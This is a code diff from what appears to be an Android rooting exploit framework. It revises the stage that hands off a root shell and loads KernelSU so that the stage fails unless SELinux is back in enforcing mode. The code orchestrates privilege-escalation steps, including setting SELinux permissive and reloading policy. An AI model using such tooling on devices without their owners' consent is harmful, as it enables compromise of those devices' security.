@@ -25,7 +25,6 @@ namespace ghostlock::session::frontend {
     /* Stage: settle, root-shell handoff and KernelSU late-load. */
     StageResult run_root_child_handoff(ExploitSession &session, const VictimChain &chain) {
         const int32_t child_alive = chain.child_alive;
-        const int32_t seccomp_ok = chain.seccomp_ok;
         const int32_t ever_rooted = chain.ever_rooted;
         /* SESSION-02: the victim protocol pipes and parked handoff state are owned
          * by the session; the child pid is owned by the victim context. */
@@ -81,11 +80,18 @@ namespace ghostlock::session::frontend {
                 session::g_exploit_session.profile.handoff_enforce_poll_interval_ms();
         const HandoffProbeResult handoff_result =
                 handoff_probe_run(handoff_policy, config::runtime_config_snapshot().ksu_log_path);
+        /* Fail closed on the handoff (2026-11-29): a manager is "ready" only
+         * when SELinux was actually restored. The 2026-11-28 run looked ready
+         * from a pre-fixup "[+] KernelSU already loaded" line while the root
+         * script had died inside the policy fixup, leaving the device
+         * permissive; a permissive device is not a usable result, so the stage
+         * fails and the app turns it into the reboot prompt. */
+        const int32_t kernelsu_ready =
+                (handoff_result.ready() && handoff_result.enforce_ok) ? 1 : 0;
         if (handoff_result.enforce_ok)
             pr_info("enforce=1 (enforcing)\n");
-        else if (handoff_result.ready())
+        else
             pr_warning("enforce=0 (still permissive)\n");
-        const int32_t kernelsu_ready = handoff_result.ready() ? 1 : 0;
 
         /* Fixup: permissive, load_policy, late-load. Module init re-enforces;
          * policy reload keeps it working after enforcing is back. The summary
@@ -96,14 +102,18 @@ namespace ghostlock::session::frontend {
                 pr_success("KernelSU ready\n");
             else
                 pr_success("root manager ready\n");
-        } else if (handoff_result.handoff_failed)
-            pr_warning("root manager not ready\n");
-        else if (handoff_result.ksu_log_failed)
-            pr_warning("KernelSU module load failed\n");
-        else if (seccomp_ok)
-            pr_warning("temporary root ready; KernelSU module load pending\n");
-        else
-            pr_warning("temporary root ready; KernelSU module not loaded (W3 seccomp clear failed)\n");
+        } else {
+            if (handoff_result.handoff_failed)
+                pr_error("handoff: the root manager did not become ready\n");
+            else if (handoff_result.ksu_log_failed)
+                pr_error("handoff: KernelSU module load failed\n");
+            else if (!handoff_result.ready())
+                pr_error("handoff: no root manager became ready\n");
+            else
+                pr_error("SELinux not restored (fixup or handoff incomplete); reboot before retrying\n");
+            attack::timer_mark("handoff incomplete");
+            return StageResult::Failed;
+        }
         attack::timer_mark("handoff complete");
         return StageResult::Done;
     }
